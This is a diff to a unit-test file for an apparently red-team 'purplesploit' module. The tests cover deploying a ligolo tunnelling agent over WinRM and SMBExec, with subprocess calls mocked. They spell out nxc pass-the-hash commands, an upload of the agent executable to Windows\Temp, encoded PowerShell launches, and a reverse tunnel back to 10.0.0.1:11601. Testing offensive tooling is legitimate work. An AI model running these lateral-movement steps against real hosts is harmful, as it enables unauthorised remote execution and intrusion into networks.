@@ -72,7 +72,8 @@ class TestModuleOptions:
         assert "PASSWORD" in options
         assert "LOCAL_FILE" in options
         assert "LIGOLO_SERVER" in options
-        assert "TARGET_OS" in options
+        assert "RPORT" not in options
+        assert "URL" not in options
 
     def test_rhost_required(self, ligolo_module):
         """Test that RHOST is required."""
@@ -85,11 +86,6 @@ class TestModuleOptions:
     def test_default_ligolo_server(self, ligolo_module):
         """Test default LIGOLO_SERVER value."""
         assert ligolo_module.get_option("LIGOLO_SERVER") == "127.0.0.1:11601"
-
-    def test_default_target_os(self, ligolo_module):
-        """Test default TARGET_OS value."""
-        assert ligolo_module.get_option("TARGET_OS") == "windows"
-
 
 # =============================================================================
 # Operations Tests
@@ -121,6 +117,107 @@ class TestOperations:
         assert any("SMB" in name for name in names)
         assert any("PSExec" in name for name in names)
         assert any("WMI" in name for name in names)
+        assert any("WinRM" in name for name in names)
+        assert any("SMBExec" in name for name in names)
+
+
+class TestDeployViaWinrm:
+    def test_success_requires_confirmed_upload_and_launch(self, configured_ligolo_module):
+        with patch("subprocess.run") as run, \
+             patch("purplesploit.modules.deploy.ligolo.Path.stat") as stat:
+            stat.return_value.st_size = 5
+            run.side_effect = [
+                MagicMock(returncode=0, stdout="WINRM [+] File a has been uploaded to b", stderr=""),
+                MagicMock(returncode=0, stdout="WINRM PS_LIGOLO_UPLOAD_VERIFIED", stderr=""),
+                MagicMock(returncode=0, stdout="WINRM PS_LIGOLO_LAUNCHED:4242", stderr=""),
+            ]
+            result = configured_ligolo_module.deploy_via_winrm()
+        assert result["success"] is True
+        assert result["method"] == "winrm"
+        assert run.call_args_list[0].args[0][:3] == ["nxc", "winrm", "192.168.1.100"]
+        assert "--put-file" in run.call_args_list[0].args[0]
+        assert run.call_args_list[0].args[0][-1] == r"\Windows\Temp\ligolo-agent.exe"
+        assert "Get-Item" in run.call_args_list[1].args[0][-1]
+        assert "-X" in run.call_args_list[2].args[0]
+        assert "Invoke-CimMethod" in run.call_args_list[2].args[0][-1]
+
+    def test_zero_exit_without_upload_ack_is_failure(self, configured_ligolo_module):
+        with patch("subprocess.run") as run:
+            run.return_value = MagicMock(
+                returncode=0, stdout="WINRM [-] Failed to put file", stderr="",
+            )
+            result = configured_ligolo_module.deploy_via_winrm()
+        assert result["success"] is False
+        assert result["stage"] == "upload"
+        assert run.call_count == 1
+
+    def test_hash_is_passed_as_separate_nxc_argument(self, ligolo_module):
+        ligolo_module.set_option("RHOST", "192.168.1.100")
+        ligolo_module.set_option("USERNAME", "admin")
+        ligolo_module.set_option("HASH", "deadbeef")
+        ligolo_module.set_option("LOCAL_FILE", "/path/to/agent.exe")
+        with patch("subprocess.run") as run, \
+             patch("purplesploit.modules.deploy.ligolo.Path.stat") as stat:
+            stat.return_value.st_size = 5
+            run.side_effect = [
+                MagicMock(returncode=0, stdout="WINRM [+] File a uploaded to b", stderr=""),
+                MagicMock(returncode=0, stdout="WINRM PS_LIGOLO_UPLOAD_VERIFIED", stderr=""),
+                MagicMock(returncode=0, stdout="WINRM PS_LIGOLO_LAUNCHED:4242", stderr=""),
+            ]
+            assert ligolo_module.deploy_via_winrm()["success"] is True
+        upload = run.call_args_list[0].args[0]
+        assert upload[upload.index("-H") + 1] == "deadbeef"
+
+
+class TestDeployViaSmbexec:
+    def test_upload_and_launch_use_smbexec(self, configured_ligolo_module):
+        with patch.object(configured_ligolo_module, "_upload_for_smbexec") as upload, \
+             patch.object(configured_ligolo_module, "_execute_via_smbexec") as execute:
+            upload.return_value = {
+                "success": True, "remote_path": r"C:\Windows\Temp\ligolo-agent.exe",
+            }
+            execute.return_value = {"success": True, "method": "smbexec"}
+            result = configured_ligolo_module.deploy_via_smbexec()
+        assert result == {"success": True, "method": "smbexec"}
+        upload.assert_called_once()
+        execute.assert_called_once()
+
+    def test_smbexec_command_is_noninteractive_and_hash_is_separate(self, ligolo_module):
+        with patch("subprocess.run") as run, \
+             patch("purplesploit.modules.deploy.ligolo.Path.read_bytes", return_value=(
+                 b"4242"
+             )):
+            run.side_effect = [
+                MagicMock(returncode=0, stdout="SMB [+] Executed command via smbexec", stderr=""),
+                MagicMock(returncode=0, stdout="SMB [+] File downloaded", stderr=""),
+                MagicMock(returncode=0, stdout="SMB [+] Executed command via smbexec", stderr=""),
+            ]
+            result = ligolo_module._execute_via_smbexec(
+                "192.168.1.100", "admin", None, "CORP", "deadbeef",
+                r"C:\Windows\Temp\ligolo-agent.exe", "-connect 10.0.0.1:11601",
+            )
+        assert result["success"] is True
+        argv = run.call_args_list[0].args[0]
+        assert argv[:-1] == [
+            "nxc", "smb", "192.168.1.100", "-u", "admin", "-d", "CORP",
+            "-H", "deadbeef", "--exec-method", "smbexec", "--no-output", "-x",
+        ]
+        assert "-EncodedCommand" in argv[-1]
+        assert run.call_args_list[1].args[0][0] == "smbclient"
+        assert "--pw-nt-hash" in run.call_args_list[1].args[0]
+        assert run.call_args_list[2].args[0][0] == "smbclient"
+        assert result["pid"] == 4242
+
+    def test_smbexec_failure_text_cannot_report_success(self, ligolo_module):
+        with patch("subprocess.run") as run:
+            run.return_value = MagicMock(
+                returncode=0, stdout="", stderr="STATUS_LOGON_FAILURE",
+            )
+            result = ligolo_module._execute_via_smbexec(
+                "192.168.1.100", "admin", "bad", "", None,
+                r"C:\Windows\Temp\ligolo-agent.exe", "",
+            )
+        assert result["success"] is False
 
 
 # =============================================================================
